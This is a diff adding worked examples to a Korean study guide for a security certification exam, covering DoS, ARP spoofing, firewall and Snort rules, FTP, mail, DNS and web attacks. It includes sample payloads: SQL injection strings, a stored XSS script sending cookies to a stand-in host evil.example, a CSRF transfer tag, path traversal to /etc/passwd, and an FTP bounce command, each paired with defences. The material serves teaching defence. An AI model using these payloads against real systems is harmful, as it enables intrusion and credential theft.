 <p class="where">출제기준 2과목 네트워크보안, 네트워크 기반 공격기술의 이해 및 대응, 네트워크 보안 기술</p>
+<p class="gist">공격은 <b>무엇을 소진시키는지</b>(연결 큐, 대역폭, 표)로 가르고 방어는 어느 계층에서 막는지로 가려요. 방화벽 규칙과 IPsec 모드는 직접 따라가 보면 보기가 쉽게 갈라져요.</p>
+
 <h3>서비스 거부 공격</h3>
 <div class="tbl"><table>
 <thead><tr><th>공격</th><th>원리와 대응</th></tr></thead>
@@ -207,6 +454,26 @@
 <tr><th>HTTP GET Flooding, Slowloris</th><td>정상 요청처럼 보이는 요청으로 연결과 자원을 점유해요. Slowloris는 헤더를 아주 천천히 보내요. WAF, 연결 제한으로 대응해요</td></tr>
 <tr><th>DNS, NTP 증폭(반사)</th><td>작은 질의에 큰 응답이 오는 서비스에 출발지를 피해자로 위조해서 보내요. 응답이 피해자에게 몰려요</td></tr>
 </tbody></table></div>
+<figure class="ex">
+<figcaption>Slowloris는 요청을 끝내지 않아서 연결을 붙잡아요</figcaption>
+<pre class="run" data-tool="공격자가 보내는 요청(10초마다 한 줄씩)">GET / HTTP/1.1
+Host: shop.example.com
+User-Agent: Mozilla/5.0
+X-a: 1
+X-b: 2
+X-c: 3
+<span class="c">(헤더를 끝내는 빈 줄을 끝까지 보내지 않아요)</span></pre>
+<p>HTTP 헤더는 빈 줄이 와야 끝나서 서버는 요청이 아직 오는 중이라고 믿고 연결을 열어 둬요. 이런 연결을 수백 개 만들면 서버가 동시에 받을 수 있는 연결이 가득 차요. 트래픽은 거의 안 늘어서 대역폭 감시로는 안 보이고 서버의 연결 수만 비정상이에요. 대응은 헤더를 받는 제한 시간 단축, 출발지 IP당 연결 수 제한, WAF예요.</p><!-- 확인: 손으로 만든 예예요. -->
+</figure>
+<figure class="ex">
+<figcaption>DNS 증폭이 공격자의 트래픽을 키우는 계산</figcaption>
+<ol class="steps">
+<li>공격자가 출발지 주소를 피해자 주소로 바꾼 64바이트 질의를 열린 DNS 서버에 보내요.</li>
+<li>DNS 서버는 3000바이트 응답을 피해자에게 보내요.</li>
+<li>3000 ÷ 64 ≈ 47이라서 공격자가 쓴 대역폭의 약 47배가 피해자에게 쏟아져요.</li>
+</ol>
+<p>미국 CISA 경보 TA14-017A는 DNS 증폭률을 28~54배로 적어요. 그래서 재귀 질의를 아무에게나 열어 두지 않아요. NTP 증폭도 같은 구조예요.</p>
+</figure>
 <ul>
 <li>DDoS는 봇넷 여러 대가 보내요. 제어 서버(C&amp;C)가 명령을 내리고 대표 도구가 Trinoo, TFN, Stacheldraht이고 IoT 기기를 감염시킨 Mirai도 유명해요. 대응은 트래픽 정화 센터, CDN, 임계치 제한, 블랙홀 라우팅이에요.</li>
 </ul>
@@ -219,6 +486,20 @@
 <li>스니핑은 네트워크 카드를 무차별(promiscuous) 모드로 두고 남의 패킷을 읽어요. 암호화(HTTPS, SSH)가 가장 확실한 대응이에요. 세션 하이재킹은 연결된 세션의 순서 번호를 맞춰서 끼어들어요.</li>
 <li>원격접속 공격은 Telnet, SSH, RDP에 무차별 대입을 하는 공격이에요. 계정 잠금, 키 기반 인증, 다중 인증, 접속 IP 제한, Fail2ban으로 대응해요.</li>
 </ul>
+<figure class="ex">
+<figcaption>ARP 스푸핑 전과 후의 ARP 캐시</figcaption>
+<pre class="run" data-tool="피해자 PC(192.168.0.5)에서">$ <kbd>arp -a</kbd>
+<samp>(공격 전)
+gateway (192.168.0.1) at aa:aa:aa:aa:aa:01
+(공격 후)
+gateway (192.168.0.1) at bb:bb:bb:bb:bb:66</samp></pre>
+<ol class="steps">
+<li>공격자(MAC bb:bb:bb:bb:bb:66)가 "192.168.0.1은 내 MAC이다"라는 ARP 응답을 피해자에게 계속 보내요.</li>
+<li>피해자의 ARP 캐시에서 게이트웨이의 MAC이 공격자의 것으로 바뀌어요.</li>
+<li>피해자의 모든 외부 트래픽이 공격자에게 가요. 공격자는 열어 보고 진짜 게이트웨이로 넘겨요. 피해자는 느려진 것 말고는 이상을 못 느껴요.</li>
+</ol>
+<p>같은 게이트웨이 IP에 MAC이 갑자기 바뀌면 의심해요. 정적 ARP(<code>arp -s</code>), 스위치의 Dynamic ARP Inspection, 포트 보안으로 막아요. 스위치가 MAC 테이블에 가짜 MAC을 가득 채우게 하는 MAC 플러딩은 포트당 MAC 개수를 제한해서 막고 가짜 DHCP 서버는 DHCP snooping으로 막아요.</p><!-- 확인: 손으로 만든 예예요. -->
+</figure>
 
 <h3>보안 프로토콜</h3>
 <div class="tbl"><table>
@@ -230,6 +511,28 @@
 <tr><th>Kerberos</th><td>티켓 기반 대칭키 인증. KDC(AS와 TGS)가 TGT와 서비스 티켓을 줘요. 시간 동기화가 필요해요</td></tr>
 <tr><th>RADIUS, TACACS+</th><td>중앙 인증 서버. RADIUS는 UDP 1812와 1813, TACACS+는 TCP 49</td></tr>
 </tbody></table></div>
+<figure class="ex">
+<figcaption>IPsec 전송 모드와 터널 모드의 패킷 모양</figcaption>
+<div class="tbl"><table>
+<thead><tr><th>모드</th><th>원래 패킷</th><th>보호된 패킷 구성</th></tr></thead>
+<tbody>
+<tr><td>평소</td><td colspan="2">[IP 헤더][TCP][데이터]</td></tr>
+<tr><td>전송 모드 + ESP</td><td>호스트 사이 통신</td><td>[원래 IP 헤더][<b>ESP 헤더</b>][TCP][데이터][ESP 꼬리와 인증]</td></tr>
+<tr><td>터널 모드 + ESP</td><td>VPN 장비 사이 통신</td><td>[<b>새 IP 헤더</b>][ESP 헤더][원래 IP 헤더][TCP][데이터][ESP 꼬리와 인증]</td></tr>
+</tbody></table></div>
+<p>전송 모드는 IP 헤더를 그대로 두고 페이로드만 보호해서 호스트 둘이 직접 통신할 때 써요. 터널 모드는 원래 패킷을 통째로 감싸고 새 IP 헤더를 붙여요. 본사와 지사의 VPN 장비 사이가 이 모드라서 안쪽 사설 주소가 바깥에 안 보여요. AH는 인증과 무결성만 주고 암호화하지 않아서 기밀성이 필요하면 ESP를 써요. 프로토콜 번호는 AH 51, ESP 50이고 키 교환(IKE)은 UDP 500이에요.</p>
+</figure>
+<figure class="ex">
+<figcaption>TLS 핸드셰이크의 큰 순서</figcaption>
+<ol class="steps">
+<li>클라이언트가 지원하는 TLS 버전과 암호 모음을 보내요(ClientHello).</li>
+<li>서버가 고른 암호 모음과 인증서를 보내요(ServerHello, Certificate).</li>
+<li>클라이언트가 인증서의 서명을 CA의 공개키로 확인하고 서버 이름과 유효 기간을 점검해요.</li>
+<li>양쪽이 키를 교환해서(TLS 1.3은 (EC)DHE) 같은 세션 키를 만들어요.</li>
+<li>그 뒤 데이터는 세션 키(대칭키)로 암호화하고 MAC으로 무결성을 지켜요.</li>
+</ol>
+<p>공개키는 느려서 세션 키를 만드는 데만 쓰고 실제 데이터는 빠른 대칭키로 암호화해요. 임시 키(DHE)를 쓰면 나중에 서버의 개인키가 유출돼도 지난 통신을 풀지 못해서 순방향 비밀성을 줘요. 3번에서 인증서가 틀어지면 브라우저가 경고를 띄워요.</p>
+</figure>
 
 <h3>보안 솔루션</h3>
 <ul>
@@ -240,6 +543,36 @@
 <li>차세대: SASE(네트워크와 보안을 클라우드 서비스로 합쳐요), ZTNA(항상 검증하고 최소한만 허용하는 제로 트러스트 접근), XDR(엔드포인트, 네트워크, 클라우드 탐지를 묶어서 분석해요)이에요.</li>
 <li>역추적은 공격 근원지를 거슬러 찾는 일이에요. 로그 분석, 패킷 마킹, 연결 역추적이 있어요. 악성코드 분석은 실행하지 않고 보는 정적 분석과 샌드박스에서 실행하며 보는 동적 분석으로 나뉘어요.</li>
 </ul>
+<figure class="ex">
+<figcaption>방화벽 규칙을 위에서부터 적용해 보기</figcaption>
+<pre class="run" data-tool="터미널(root)"># <kbd>iptables -P INPUT DROP</kbd>
+# <kbd>iptables -A INPUT -m conntrack --ctstate ESTABLISHED,RELATED -j ACCEPT</kbd>
+# <kbd>iptables -A INPUT -p tcp --dport 22 -s 192.168.0.0/24 -j ACCEPT</kbd>
+# <kbd>iptables -A INPUT -p tcp --dport 80 -j ACCEPT</kbd>
+# <kbd>iptables -A INPUT -p icmp -j DROP</kbd></pre>
+<div class="tbl"><table>
+<thead><tr><th>들어온 패킷</th><th>맞는 규칙</th><th>결과</th></tr></thead>
+<tbody>
+<tr><td>192.168.0.5에서 22번(ssh)으로 처음 접속</td><td class="hit">3번째 줄</td><td>허용</td></tr>
+<tr><td>203.0.113.9에서 22번으로 접속</td><td>어느 규칙에도 안 맞음</td><td class="hit">기본 정책 DROP</td></tr>
+<tr><td>누구든 80번(웹)으로 접속</td><td class="hit">4번째 줄</td><td>허용</td></tr>
+<tr><td>서버가 먼저 연 연결의 응답 패킷</td><td class="hit">2번째 줄(상태 검사)</td><td>허용</td></tr>
+<tr><td>누구든 ping</td><td>5번째 줄</td><td class="hit">버림</td></tr>
+<tr><td>23번(telnet) 접속</td><td>어느 규칙에도 안 맞음</td><td class="hit">기본 정책 DROP</td></tr>
+</tbody></table></div>
+<p>기본 정책을 DROP으로 두고 필요한 것만 허용하는 방식이 default deny예요. 규칙은 위에서 아래로 보고 처음 맞는 규칙만 적용해요. 2번째 줄이 상태 검사예요. 연결 상태를 기억해서 내가 시작한 연결의 응답은 따로 포트를 열지 않아도 통과시키는 방식이에요. 헤더만 보는 단순 패킷 필터링과 다른 점이에요. ssh 허용 규칙을 넣기 전에 기본 정책을 DROP으로 바꾸면 원격 접속이 끊겨요.</p><!-- 확인: 손으로 적은 예예요. -->
+</figure>
+<figure class="ex">
+<figcaption>Snort 규칙 한 줄과 탐지 방식</figcaption>
+<pre class="run" data-tool="Snort 규칙">alert tcp any any -&gt; $HOME_NET 80 (msg:"SQL injection attempt"; content:"' OR '1'='1"; nocase; sid:1000001; rev:1;)</pre>
+<div class="tbl"><table>
+<thead><tr><th>상황</th><th>탐지 방식</th><th>이유</th></tr></thead>
+<tbody>
+<tr><td>위 규칙에 걸리는 알려진 공격 문자열</td><td class="hit">오용(시그니처) 탐지</td><td>규칙에 적힌 패턴과 일치</td></tr>
+<tr><td>평소 하루 100건이던 로그인 실패가 갑자기 5만 건</td><td class="hit">이상 탐지</td><td>평소 기준과 달라서 알림</td></tr>
+</tbody></table></div>
+<p><code>-&gt;</code>는 방향이에요. 어떤 출발지와 포트에서 우리 망의 80번으로 가는 TCP 패킷 중 본문에 지정한 문자열이 있으면 경고를 내요. 이 규칙은 알려진 문자열만 잡으니 오탐이 적은 대신 새 공격은 놓쳐요. 이상 탐지는 새 공격도 잡지만 정상 변화까지 경고해서 오탐이 많아요. IDS는 알리기만 하고 경로에 끼어 있는 IPS는 차단까지 해요.</p>
+</figure>
 <div class="mix"><h4>헷갈리는 것</h4>
 <ul>
 <li>AH는 암호화하지 않아요. 기밀성은 ESP만 줘요.</li>
@@ -256,12 +589,33 @@
 <section id="k5">
 <h2>서비스 보안 (FTP, 메일, DNS, DB)</h2>
 <p class="where">출제기준 3과목 어플리케이션보안, 인터넷 응용 보안(FTP, 메일, DNS, DB)</p>
+<p class="gist">서비스마다 <b>포트, 평문 여부, 대표 공격</b> 세 가지를 짝지어 외워요. FTP는 능동과 수동의 연결 방향, 메일은 SPF와 DKIM과 DMARC의 역할, DNS는 영역 전송과 캐시 오염이 핵심이에요.</p>
+
 <h3>FTP</h3>
 <ul>
 <li>제어 연결은 TCP 21이에요. 능동(active) 모드는 서버가 20번 포트에서 클라이언트로 데이터 연결을 걸어서 클라이언트 쪽 방화벽에 막혀요. 수동(passive) 모드는 클라이언트가 서버가 알려 준 임시 포트로 걸어서 방화벽 환경에 알맞아요.</li>
 <li>FTP는 평문이라 SFTP(SSH 위, 22)나 FTPS(TLS)를 써요. 익명 로그인을 끄고 사용자를 홈 디렉터리에 가두고(chroot) 쓰기 권한을 최소로 줘요.</li>
 <li>FTP bounce 공격은 PORT 명령에 제3자 주소를 넣어서 서버가 대신 스캔하게 만들어요. TFTP는 UDP 69이고 인증이 없어요.</li>
 </ul>
+<figure class="ex">
+<figcaption>PORT와 227 응답에 담긴 포트 번호 계산</figcaption>
+<pre class="run" data-tool="FTP 제어 연결(TCP 21)">클라이언트: PORT 192,168,0,5,195,80
+서버:       200 PORT command successful.
+클라이언트: PASV
+서버:       227 Entering Passive Mode (203,0,113,10,117,48).</pre>
+<ol class="steps">
+<li><code>PORT 192,168,0,5,195,80</code>에서 앞 네 칸은 클라이언트 주소 192.168.0.5예요.</li>
+<li>뒤 두 칸이 포트예요. 앞 숫자에 256을 곱해 뒤 숫자를 더하면 195 × 256 + 80 = 50000이에요.</li>
+<li>227 응답의 <code>(203,0,113,10,117,48)</code>도 같아요. 서버 203.0.113.10의 117 × 256 + 48 = 30000번이에요.</li>
+</ol>
+<p>능동 모드(PORT)에서는 클라이언트가 "내 50000번으로 데이터를 보내라"고 알려 주고 서버가 서버의 20번 포트에서 클라이언트로 연결을 걸어요. 클라이언트 PC의 방화벽은 바깥에서 들어오는 연결을 막으므로 능동 모드가 실패해요. 수동 모드(PASV)에서는 서버가 "내 30000번으로 와라"고 하고 클라이언트가 먼저 연결을 걸어서 방화벽을 통과해요. 그래서 수동 모드가 방화벽 환경에 알맞아요.</p>
+</figure>
+<figure class="ex">
+<figcaption>FTP bounce 공격이 PORT를 악용하는 모양</figcaption>
+<pre class="run" data-tool="공격자가 FTP 서버에 보내는 명령">PORT 198,51,100,20,0,25
+LIST</pre>
+<p>공격자가 PORT에 제3자(198.51.100.20)의 25번 포트를 적으면 FTP 서버가 대신 그 포트로 연결을 걸어요. 공격자는 숨은 채로 서버를 시켜 다른 호스트를 스캔하거나 접속을 시도하게 만들어요. PORT의 주소가 제어 연결의 상대와 다르면 거부하는 설정이 대응이에요. TFTP는 UDP 69이고 인증이 없어요.</p><!-- 확인: 손으로 만든 예예요. -->
+</figure>
 
 <h3>메일</h3>
 <div class="tbl"><table>
@@ -271,6 +625,31 @@
 <tr><th>POP3</th><td>110, TLS는 995. 기본은 내려받고 서버에서 지움</td></tr>
 <tr><th>IMAP</th><td>143, TLS는 993. 서버에 두고 동기화</td></tr>
 </tbody></table></div>
+<figure class="ex">
+<figcaption>열린 릴레이 점검 대화</figcaption>
+<pre class="run" data-tool="외부에서 mail.example.com의 25번에 접속">220 mail.example.com ESMTP Postfix
+<kbd>HELO test.example.net</kbd>
+250 mail.example.com
+<kbd>MAIL FROM:&lt;a@example.net&gt;</kbd>
+250 2.1.0 Ok
+<kbd>RCPT TO:&lt;victim@gmail.com&gt;</kbd>
+554 5.7.1 &lt;victim@gmail.com&gt;: Relay access denied</pre>
+<p>이 서버는 외부에서 온 메일이 제3자 주소로 가는 것을 거부해서 정상이에요. 같은 요청에 <code>250 2.1.5 Ok</code>가 오면 열린 릴레이라서 스팸 업자가 이 서버를 중계에 써요. SMTP의 <code>VRFY</code>와 <code>EXPN</code>은 사용자 존재를 확인해 줘서 꺼요.</p><!-- 확인: 손으로 적은 예예요. -->
+</figure>
+<figure class="ex">
+<figcaption>SPF, DKIM, DMARC를 DNS 레코드로 읽기</figcaption>
+<pre class="run" data-tool="example.com의 DNS TXT 레코드">example.com.                       TXT  "v=spf1 ip4:203.0.113.10 include:_spf.mailhost.example -all"
+sel1._domainkey.example.com.       TXT  "v=DKIM1; k=rsa; p=MIGfMA0GCSq..."
+_dmarc.example.com.                TXT  "v=DMARC1; p=reject; rua=mailto:dmarc@example.com"</pre>
+<div class="tbl"><table>
+<thead><tr><th>레코드</th><th>하는 일</th><th>이 예에서</th></tr></thead>
+<tbody>
+<tr><td>SPF</td><td>이 도메인으로 보내도 되는 서버를 적음</td><td class="hit">203.0.113.10 등만 허용, 나머지는 거부(<code>-all</code>)</td></tr>
+<tr><td>DKIM</td><td>메일에 서명하고 공개키를 DNS에 둠</td><td class="hit">selector sel1의 공개키(<code>p=</code>)로 서명을 검증</td></tr>
+<tr><td>DMARC</td><td>SPF, DKIM 결과가 From 주소와 맞는지 보고 실패 때의 처리를 정함</td><td class="hit"><code>p=reject</code>, 실패하면 받는 쪽이 거부</td></tr>
+</tbody></table></div>
+<p>203.0.113.99에서 <code>From: ceo@example.com</code>으로 온 메일은 SPF 목록에 없는 서버라서 SPF가 실패하고 서명도 없으니 DKIM도 실패해요. DMARC의 정책이 reject라서 받는 서버가 이 메일을 거부해요. DMARC의 처리 값은 <code>none</code>, <code>quarantine</code>, <code>reject</code> 세 가지예요. 메일 본문을 암호화하고 서명하는 건 S/MIME과 PGP예요.</p><!-- 확인: 손으로 만든 예예요. -->
+</figure>
 <ul>
 <li>오픈 릴레이는 인증 없이 아무 메일이나 전달해 주는 서버예요. 스팸 경유지가 되니 막아요.</li>
 <li>SPF는 DNS TXT에 발신 허용 IP를 적어서 출발지 위조를 막고 DKIM은 메일에 서명하고 공개키를 DNS에 둬요. DMARC는 SPF와 DKIM 결과가 From 주소와 맞는지 보고 실패 때의 처리(none, quarantine, reject)를 정해요.</li>
@@ -278,6 +657,28 @@
 </ul>
 
 <h3>DNS</h3>
+<figure class="ex">
+<figcaption>영역 전송을 막은 서버와 열어 둔 서버</figcaption>
+<pre class="run" data-tool="터미널">$ <kbd>dig @192.168.0.2 example.com AXFR</kbd>
+<samp>; Transfer failed.</samp>
+$ <kbd>dig @192.168.0.3 example.com AXFR</kbd>
+<samp>example.com.   86400 IN SOA ns1.example.com. admin.example.com. 2026121001 ...
+www.example.com. 86400 IN A 192.168.0.10
+mail.example.com. 86400 IN A 192.168.0.20
+db.example.com.   86400 IN A 192.168.0.50
+; Query time: 3 msec</samp></pre>
+<p>첫 서버는 <code>allow-transfer</code>가 보조 서버만 허용해서 외부의 AXFR이 실패해요. 둘째 서버는 열려 있어서 영역 전체의 이름과 주소를 통째로 가져가요. 공격자가 내부 서버의 이름 목록을 얻어요. 영역 전송은 TCP 53을 쓰고 보조 서버에게만 허용해요.</p><!-- 확인: 손으로 적은 예예요. -->
+</figure>
+<figure class="ex">
+<figcaption>캐시 포이즈닝이 성공하는 순간</figcaption>
+<ol class="steps">
+<li>사용자가 <code>bank.example.com</code>의 주소를 리졸버에게 물어요. 리졸버가 권한 서버에게 질의를 보내요(질의 ID 하나와 출발지 포트 하나를 달아요).</li>
+<li>공격자가 진짜 응답이 오기 전에 같은 ID와 포트를 맞춘 가짜 응답(주소 203.0.113.66)을 대량으로 보내요.</li>
+<li>리졸버가 먼저 맞는 응답을 믿고 캐시에 저장해요.</li>
+<li>이후 이 리졸버를 쓰는 모든 사용자가 bank.example.com을 가짜 주소로 접속해요.</li>
+</ol>
+<p>질의 ID와 출발지 포트를 무작위로 하면 공격자가 맞출 확률이 줄어요. DNSSEC은 응답에 서명(RRSIG)이 붙어서 가짜를 걸러내요. 서명은 출처와 무결성을 보장하고 기밀성은 주지 않아서 감청은 못 막아요. 레코드는 DNSKEY, RRSIG, DS, NSEC이에요.</p>
+</figure>
 <ul>
 <li>질의는 UDP 53, 영역 전송(AXFR)은 TCP 53이에요. 영역 전송은 보조 서버에게만 허용해요(<code>allow-transfer</code>). 재귀 질의는 내부 사용자에게만 허용하고(<code>allow-recursion</code>) 버전 정보를 숨겨요.</li>
 <li>캐시 포이즈닝은 리졸버 캐시에 가짜 응답을 넣는 공격이에요. 질의 ID와 출발지 포트를 무작위로 하고 DNSSEC으로 대응해요. DNSSEC은 서명으로 응답의 출처와 무결성을 보장하고 기밀성은 주지 않아요. 레코드는 DNSKEY, RRSIG, DS, NSEC이에요.</li>
@@ -291,6 +692,16 @@
 <li>DB 접근제어는 게이트웨이나 에이전트로 쿼리를 중간에서 통제해요. 개인정보는 마스킹해서 보여 줘요.</li>
 <li>공격에는 SQL Injection, 권한 상승, 추론(inference), 집계(aggregation) 공격이 있어요.</li>
 </ul>
+<figure class="ex">
+<figcaption>뷰로 열과 개인정보 가리기</figcaption>
+<pre class="run" data-tool="SQL">CREATE VIEW emp_public AS
+SELECT name, dept, substr(rrn,1,8) || '******' AS rrn_masked FROM emp;
+SELECT * FROM emp_public;</pre>
+<table class="grid"><thead><tr><th>name</th><th>dept</th><th>rrn_masked</th></tr></thead><tbody><tr><td>kim</td><td>dev</td><td>900101-1******</td></tr><tr><td>lee</td><td>hr</td><td>950505-2******</td></tr></tbody></table>
+<pre class="run" data-tool="SQL">GRANT SELECT ON emp_public TO hr_clerk;
+REVOKE ALL ON emp FROM hr_clerk;</pre>
+<p>emp 표에는 salary와 주민등록번호 전체가 들어 있어요. 일반 담당자에게는 뷰만 읽을 권한을 주고 원본 표의 권한은 회수해서 salary 열과 주민번호 뒷자리를 못 보게 해요. 최소 권한 원칙이에요. 접근 권한은 부여(<code>GRANT</code>)와 회수(<code>REVOKE</code>)로 관리해요.</p>
+</figure>
 <div class="mix"><h4>헷갈리는 것</h4>
 <ul>
 <li>DNSSEC은 변조를 막지만 감청은 못 막아요.</li>
@@ -305,6 +716,8 @@
 <section id="k6">
 <h2>웹, 전자상거래, 개발 보안</h2>
 <p class="where">출제기준 3과목 어플리케이션보안, Web/App 보안, 전자 상거래 보안, 어플리케이션 보안 취약점</p>
+<p class="gist">웹 공격은 <b>입력이 어디서 해석되는지</b>로 갈라요. SQL이면 SQL Injection, 브라우저의 스크립트이면 XSS, 로그인된 사용자의 요청이면 CSRF, 서버의 경로이면 디렉터리 트래버설이에요.</p>
+
 <h3>웹 공격과 대응</h3>
 <div class="tbl"><table>
 <thead><tr><th>공격</th><th>원리와 대응</th></tr></thead>
@@ -318,6 +731,75 @@
 <tr><th>SSRF</th><td>서버가 공격자가 준 URL로 요청을 보내서 내부 망이나 클라우드 메타데이터를 읽어요. 허용 목록, 내부 주소 차단으로 막아요</td></tr>
 <tr><th>IDOR</th><td>번호만 바꿔서 남의 자료를 봐요. 서버에서 소유자를 확인해요</td></tr>
 </tbody></table></div>
+<figure class="ex">
+<figcaption>로그인 질의에 SQL이 섞이는 과정</figcaption>
+<pre class="run" data-tool="Python">q = "SELECT name FROM users WHERE name='%s' AND pw='%s'" % (name, pw)</pre>
+<div class="tbl"><table>
+<thead><tr><th>입력(이름, 비밀번호)</th><th>실제로 만들어진 질의</th><th>결과</th></tr></thead>
+<tbody>
+<tr><td>kim, k1pw</td><td>... WHERE name='kim' AND pw='k1pw'</td><td>kim 로그인</td></tr>
+<tr><td>kim, wrong</td><td>... WHERE name='kim' AND pw='wrong'</td><td>실패</td></tr>
+<tr><td>kim, <code>' OR '1'='1</code></td><td>... WHERE name='kim' AND pw='<b>' OR '1'='1</b>'</td><td class="hit">세 사람 전부 반환</td></tr>
+<tr><td><code>admin'--</code>, x</td><td>... WHERE name='admin'<b>--</b>' AND pw='x'</td><td class="hit">admin 로그인</td></tr>
+</tbody></table></div>
+<pre class="run" data-tool="실행 결과(SQLite)">SELECT name FROM users WHERE name='kim' AND pw='' OR '1'='1'
+  -> [('kim',), ('lee',), ('admin',)]
+SELECT name FROM users WHERE name='admin'--' AND pw='x'
+  -> [('admin',)]</pre>
+<!-- 확인: users 표를 SQLite로 만들어 돌린 결과 -->
+<p>세 번째 줄은 입력의 따옴표가 문자열을 닫고 <code>OR '1'='1'</code>이 조건 뒤에 붙어요. AND가 먼저 계산되지만 OR 뒤의 <code>'1'='1'</code>이 항상 참이라서 모든 줄이 통과해요. 네 번째 줄은 <code>--</code> 뒤를 주석으로 처리해서 비밀번호 검사가 통째로 사라져요. 공격자가 비밀번호를 몰라도 로그인돼요.</p>
+</figure>
+<figure class="ex">
+<figcaption>UNION으로 다른 열을 읽어 내기와 prepared statement</figcaption>
+<pre class="run" data-tool="실행 결과(SQLite)">SELECT name FROM users WHERE id=0 UNION SELECT pw FROM users
+  -> [('adminpw',), ('k1pw',), ('l2pw',)]
+
+bind ('kim', "' OR '1'='1") -> []
+bind ("admin'--", 'x') -> []</pre>
+<pre class="run" data-tool="Python">c.execute("SELECT name FROM users WHERE name=? AND pw=?", (name, pw))</pre>
+<p>id에 <code>0 UNION SELECT pw FROM users</code>를 넣으면 name 자리에 모든 비밀번호가 나와요. 반면 Prepared Statement는 질의의 모양을 먼저 정하고 입력은 값으로만 넣어요(바인딩). 같은 공격 문자열을 넣어도 따옴표가 문자 그대로 비교돼서 결과가 빈 목록이에요. 입력 검증, 최소 권한의 DB 계정, 오류 메시지 숨김도 같이 써요.</p>
+</figure>
+<figure class="ex">
+<figcaption>XSS 입력을 이스케이프하면 글자로만 보여요</figcaption>
+<pre class="run" data-tool="게시글 본문에 저장된 입력">&lt;script&gt;document.location='http://evil.example/?c='+document.cookie&lt;/script&gt;</pre>
+<pre class="run" data-tool="Python">import html
+print(html.escape(s))
+<samp>&amp;lt;script&amp;gt;document.location=&amp;#x27;http://evil.example/?c=&amp;#x27;+document.cookie&amp;lt;/script&amp;gt;</samp></pre>
+<p>그대로 출력하면 이 게시글을 여는 모든 사용자의 브라우저에서 스크립트가 돌아서 쿠키가 공격자 서버로 가요. 게시글에 저장된 경우라서 저장형 XSS예요. 링크의 파라미터에 담겨 한 번만 반사되면 반사형이에요. 위 결과는 HTML 인코딩(출력 이스케이프)을 한 모양이라서 <code>&lt;</code>가 글자 그대로 화면에 보이고 실행되지 않아요. 쿠키에 <code>HttpOnly</code>를 달면 스크립트가 쿠키를 읽지 못해요.</p>
+</figure>
+<figure class="ex">
+<figcaption>CSRF는 로그인한 브라우저가 대신 요청을 보내요</figcaption>
+<pre class="run" data-tool="공격자 페이지(evil.example)">&lt;img src="https://bank.example/transfer?to=attacker&amp;amount=1000000" width="0" height="0"&gt;</pre>
+<ol class="steps">
+<li>사용자가 bank.example에 로그인해서 세션 쿠키가 브라우저에 있어요.</li>
+<li>다른 탭에서 공격자의 페이지를 열면 위 이미지 요청이 자동으로 bank.example로 가요.</li>
+<li>브라우저가 쿠키를 자동으로 붙여서 서버는 사용자가 직접 한 요청으로 여겨요.</li>
+</ol>
+<p>XSS는 사용자의 브라우저에서 스크립트가 돌고 CSRF는 사용자의 인증 상태로 요청이 가는 점이 달라요. 대응은 요청마다 서버가 낸 CSRF 토큰을 확인하는 것이고 쿠키의 <code>SameSite</code> 속성, 중요한 작업의 재인증도 써요. 이체 같은 상태를 바꾸는 요청에 GET을 쓰지 않는 것도 도움이 돼요.</p>
+</figure>
+<figure class="ex">
+<figcaption>../로 업로드 폴더 밖 읽기</figcaption>
+<pre class="run" data-tool="Python">import os
+base = "/var/www/uploads"
+for name in ("a.png", "../../../etc/passwd", "sub/../b.png"):
+    p = os.path.normpath(os.path.join(base, name))
+    print(repr(name), "->", p, "| inside:", p.startswith(base + "/"))
+<samp>'a.png' -> /var/www/uploads/a.png | inside: True
+'../../../etc/passwd' -> /etc/passwd | inside: False
+'sub/../b.png' -> /var/www/uploads/b.png | inside: True</samp></pre>
+<p>요청 이름을 그대로 경로에 붙이면 <code>../</code> 셋이 uploads, www, var를 차례로 올라가서 <code>/etc/passwd</code>를 읽어요. 경로를 정규화한 뒤 업로드 폴더 안인지 확인하면 막혀요. 허용 목록으로 파일 이름을 제한하는 방법도 있어요. 비슷한 이름의 OS Command Injection은 입력이 셸 명령에 들어가는 공격이라서 셸을 안 쓰는 API로 막아요.</p>
+</figure>
+<figure class="ex">
+<figcaption>업로드와 IDOR는 서버가 무엇을 확인하는지의 문제예요</figcaption>
+<div class="tbl"><table>
+<thead><tr><th>요청</th><th>문제</th><th>서버가 해야 할 확인</th></tr></thead>
+<tbody>
+<tr><td><code>POST /upload</code> 파일 이름 <code>shell.php</code></td><td class="hit">웹쉘 업로드</td><td>확장자 허용 목록, 업로드 폴더의 실행 권한 제거, 파일 이름 바꾸기</td></tr>
+<tr><td><code>GET /orders/1002</code> (내 주문은 1001)</td><td class="hit">IDOR</td><td>로그인한 사용자가 1002의 소유자인지 서버에서 확인</td></tr>
+<tr><td><code>GET /fetch?url=http://10.0.0.5/admin</code></td><td class="hit">SSRF</td><td>도착지 허용 목록, 내부 주소 차단</td></tr>
+</tbody></table></div>
+<p>세 줄 모두 요청의 숫자나 이름만 바꾼 것인데 서버가 확인하지 않으면 통해요. IDOR는 주문번호를 하나 올려 보는 것으로 남의 자료를 봐요.</p>
+</figure>
 <ul>
 <li>HTTP 메서드 중 TRACE는 끄고 PUT, DELETE는 필요한 곳만 열어요. 쿠키는 <code>Secure</code>(HTTPS에서만), <code>HttpOnly</code>(스크립트 접근 금지), <code>SameSite</code>를 설정해요.</li>
 <li>OWASP Top 10:2025는 A01 접근통제 취약점(Broken Access Control), A02 보안 설정 오류, A03 소프트웨어 공급망 실패, A04 암호화 실패, A05 인젝션 순서로 시작해요. 2021판에서 1위였던 접근통제 취약점이 계속 1위예요.</li>
@@ -329,6 +811,16 @@
 <li>SET는 카드 거래용 프로토콜이에요. 이중 서명은 주문 정보(OI)와 지불 정보(PI)의 해시를 합쳐서 서명해요. 판매자는 PI를 못 보고 은행은 OI를 못 보지만 둘이 같은 거래임을 확인해요.</li>
 <li>에스크로는 제3자가 대금을 맡았다가 거래가 끝나면 넘겨줘요. 전자서명으로 거래의 부인을 막아요.</li>
 </ul>
+<figure class="ex">
+<figcaption>SET 이중 서명이 정보를 나눠 보여 주는 방식</figcaption>
+<ol class="steps">
+<li>고객이 주문 정보(OI)와 지불 정보(PI)의 해시를 각각 만들어요.</li>
+<li>두 해시를 이어 붙여 다시 해시하고 고객의 개인키로 서명해요(이중 서명).</li>
+<li>판매자에게는 OI와 PI의 해시, 이중 서명을 보내요. 판매자는 PI의 내용을 못 봐요.</li>
+<li>은행에게는 PI와 OI의 해시, 이중 서명을 보내요. 은행은 OI의 내용을 못 봐요.</li>
+<li>둘 다 이중 서명을 고객의 공개키로 확인해서 두 정보가 같은 거래 하나에서 나온 걸 알아요.</li>
+</ol>
+</figure>
 
 <h3>개발 보안</h3>
 <ul>
@@ -351,6 +843,8 @@
 <section id="k7">
